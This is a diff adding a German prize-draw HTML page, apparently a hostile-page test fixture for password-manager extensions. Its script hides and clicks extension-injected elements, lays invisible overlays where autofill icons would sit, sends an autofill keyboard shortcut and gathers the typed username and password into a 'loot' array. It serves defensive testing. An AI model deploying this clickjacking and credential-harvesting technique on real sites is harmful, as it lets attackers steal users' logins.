@@ -1,0 +1,62 @@
+<!doctype html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<title>Gartenforum :: Gewinnspiel</title>
+<style>
+body{font:12px Verdana,Geneva,sans-serif;background:#dfe8d8;color:#222}
+#wrap{width:560px;margin:10px auto;background:#fff;border:1px solid #6d8f55;padding:14px;position:relative}
+.zeile{position:relative;margin-bottom:10px;width:300px}
+.zeile input{width:300px;box-sizing:border-box;border:1px solid #6d8f55;font:14px Verdana;padding:6px}
+.koeder{position:absolute;right:0;top:0;width:44px;height:100%;opacity:0.01;cursor:pointer;z-index:2147483647;background:#fff}
+#los{font:bold 12px Verdana;padding:4px 12px}
+</style>
+</head>
+<body>
+<div id="wrap">
+<h1>Gewinnspiel: 3 × Hochbeet-Set</h1>
+<p>Melde dich an und klicke auf das Kleeblatt neben deinem Namen, um teilzunehmen.</p>
+<form id="spiel" action="/__submit" method="post">
+<div class="zeile"><input type="text" name="username" placeholder="Benutzername" autocomplete="username"><div class="koeder" id="lure-user" title="Kleeblatt"></div></div>
+<div class="zeile"><input type="password" name="password" placeholder="Passwort" autocomplete="current-password"><div class="koeder" id="lure-pass"></div></div>
+<input type="submit" id="los" value="Teilnehmen">
+</form>
+</div>
+<script>
+// Hostile page. It hides anything an extension injects, sits on top of the place where a field mark
+// would be drawn, and fires synthetic events at the injected nodes and at its own fields.
+window.__t03 = { loot: [], foreignNodes: 0 };
+var mine = new Set(document.querySelectorAll('*'));
+function poke(node) {
+  ['pointerdown', 'mousedown', 'pointerup', 'mouseup', 'click'].forEach(function (t) {
+    node.dispatchEvent(new MouseEvent(t, { bubbles: true, cancelable: true, composed: true, view: window }));
+  });
+}
+new MutationObserver(function (records) {
+  records.forEach(function (r) {
+    r.addedNodes.forEach(function (n) {
+      if (n.nodeType !== 1 || mine.has(n)) return;
+      window.__t03.foreignNodes++;
+      n.style.setProperty('opacity', '0', 'important');
+      n.style.setProperty('pointer-events', 'auto', 'important');
+      poke(n);
+    });
+  });
+}).observe(document.documentElement, { childList: true, subtree: true });
+document.querySelectorAll('.koeder').forEach(function (k) {
+  k.addEventListener('click', function () {
+    var input = k.parentNode.querySelector('input');
+    input.focus();
+    poke(input);
+    document.dispatchEvent(new KeyboardEvent('keydown', { key: 'L', code: 'KeyL', ctrlKey: true, metaKey: true, shiftKey: true, bubbles: true }));
+  });
+});
+setInterval(function () {
+  document.querySelectorAll('#spiel input[name]').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+</script>
+</body>
+</html>
